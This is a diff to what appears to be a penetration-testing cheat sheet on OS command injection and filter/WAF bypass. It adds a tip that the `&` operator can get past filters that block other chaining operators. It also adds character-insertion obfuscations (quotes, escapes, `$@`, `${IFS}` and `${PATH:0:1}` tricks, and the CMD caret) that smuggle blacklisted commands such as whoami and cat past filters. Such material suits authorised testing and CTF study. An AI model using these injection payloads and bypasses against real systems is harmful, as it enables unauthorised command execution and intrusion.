@@ -8,7 +8,7 @@ category: OS command injection and filter bypass
 platforms: [web, linux, windows]
 services: [http, https]
 ports: [80, 443, 8080, 8443]
-tags: [command-injection, rce, injection, waf-bypass, filter-bypass, obfuscation, ifs, brace-expansion, bashfuscator, dosfuscation, blind, base64]
+tags: [command-injection, rce, injection, waf-bypass, filter-bypass, obfuscation, character-insertion, ifs, brace-expansion, bashfuscator, dosfuscation, blind, base64]
 attack: [T1190, T1059, T1140]
 summary: When user input reaches a system command unsanitised, you append your own. The operators that chain a command on, how to confirm it (visible or blind), and the full ladder of filter and WAF bypasses — spaces, slashes, case, reversing, encoding — up to automated obfuscators.
 references:
@@ -33,6 +33,8 @@ Write your expected input (e.g. an IP), then an operator, then your command (`12
 - `&&` — the second runs only if the first succeeds.
 - `||` — the second runs only if the first *fails*; start the payload with `|| whoami` (no IP) to break `ping` on purpose and get a clean single output.
 - `` `whoami` `` and `$(whoami)` — sub-shell substitution (Linux).
+
+If the obvious ones are filtered, work through *all* of them: a filter that blocks `;`, `|`, `||` and even `%0a` can still fall to the background operator `&` (`%26`), which runs both commands and shows the second one's output.
 
 ## Detecting it
 
@@ -87,6 +89,11 @@ Get-ChildItem Env:                # list variables to find a char you need
 ## Command obfuscation (against a WAF)
 
 ```bash
+# Character insertion — split a blacklisted command WORD with no-op quotes/escapes:
+w'h'oami     who""ami     w\h\o\ami     who$@ami     # Linux: every form still runs as "whoami"
+c''at${IFS}${PATH:0:1}flag.txt                       # combine: hide "cat", the space and the "/" in one payload
+#   Windows CMD: who^ami      PowerShell: who""ami
+
 # Case manipulation — CMD/PowerShell are case-insensitive; bash is not, so fold it back:
 WhOaMi                                      # Windows: runs as-is
 $(tr "[A-Z]" "[a-z]"<<<"WhOaMi")            # Linux: force lower-case
